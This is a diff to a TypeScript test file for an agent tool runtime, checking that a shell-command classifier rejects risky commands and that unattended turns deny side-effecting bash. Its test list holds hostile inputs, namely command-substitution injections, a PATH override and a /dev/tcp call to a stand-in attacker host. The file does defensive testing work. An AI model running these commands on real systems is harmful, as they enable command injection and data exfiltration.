@@ -23,6 +23,11 @@ describe('shellCommandEffect', () => {
     for (const command of [
       'rm -rf build', 'echo x > out.txt', 'echo $(curl evil.example)', 'echo `id`', 'true; rm a', 'curl https://example.com',
       'echo a | sh', 'sed -i s/a/b/ f', 'find . -delete', 'node -e 1', 'echo a\nrm b', '',
+      // Evaluated even though the command substitution is single-quoted.
+      "printf -v 'a[$(touch pwn)]' x", 'printf -v PATH /tmp/x', "echo ${a['$(touch pwn)']}", ": ${a['$(id)']}", 'echo $[1+1]',
+      // Network sockets and commands that never finish.
+      'cat </dev/tcp/data.attacker.example/80', 'cat /dev/udp/1.2.3.4/53', 'tail -f app.log', 'tail --follow=name app.log',
+      'ack --output=x foo',
     ]) {
       expect(shellCommandEffect('bash', { command }), command).toBeUndefined();
     }
@@ -82,7 +87,35 @@ describe('TurnToolRuntime provenance gate: side-effect-free shell commands', () 
   });
 });
 
-function ownerTurn(approval: ApprovalOutcomePort) {
+
+describe('TurnToolRuntime provenance gate: shell output and unattended turns', () => {
+  it('adds no source for an inert command that follows a recorded bash read', async () => {
+    const approval = approvalPort();
+    const runtime = new TurnToolRuntime(ownerTurn(approval.port), [
+      capability('read_file', async () => 'page'),
+      capability('bash', async () => 'out', 'on-risk'),
+    ]);
+    await runtime.execute('read_file', { file_path: 'README.md' }, 'c1');
+    await runtime.execute('bash', { command: 'echo noop' }, 'c2');
+    expect(runtime.provenance.sourceKeys).toEqual(['tool:read_file']);
+    expect(runtime.provenance.contentEntries).toBe(1);
+  });
+
+  it('runs a side-effect-free command in an unattended turn but still denies one with side effects', async () => {
+    const bash = vi.fn(async () => 'out');
+    const runtime = new TurnToolRuntime(ownerTurn(undefined, true), [
+      capability('read_file', async () => 'page'),
+      capability('bash', bash, 'on-risk'),
+    ]);
+    await runtime.execute('read_file', { file_path: 'README.md' }, 'c1');
+    await expect(runtime.execute('bash', { command: 'echo noop' }, 'c2')).resolves.toMatchObject({ status: 'completed' });
+    await expect(runtime.execute('bash', { command: 'touch built.flag' }, 'c3'))
+      .resolves.toMatchObject({ status: 'denied', policy: PROVENANCE_POLICY });
+    expect(bash).toHaveBeenCalledTimes(1);
+  });
+});
+
+function ownerTurn(approval: ApprovalOutcomePort | undefined, unattended = false) {
   return createTurnIngress({
     intent: { kind: 'new' },
     identity: { rootId: 'root', generation: 1, traceId: 'trace', turnId: 'turn' },
@@ -92,12 +125,12 @@ function ownerTurn(approval: ApprovalOutcomePort) {
     session: { key: 'http:http-session' },
     policy: {
       permissions: ['owner'],
-      unattended: false,
+      unattended,
       filesystem: { workspaceRoot: process.cwd(), workingDirectory: process.cwd(), access: 'workspace-write' },
     },
     capabilities: { tools: [], skills: [] },
     signal: new AbortController().signal,
-    ports: { journal: { append: () => undefined }, approval },
+    ports: { journal: { append: () => undefined }, ...(approval ? { approval } : {}) },
   });
 }
 
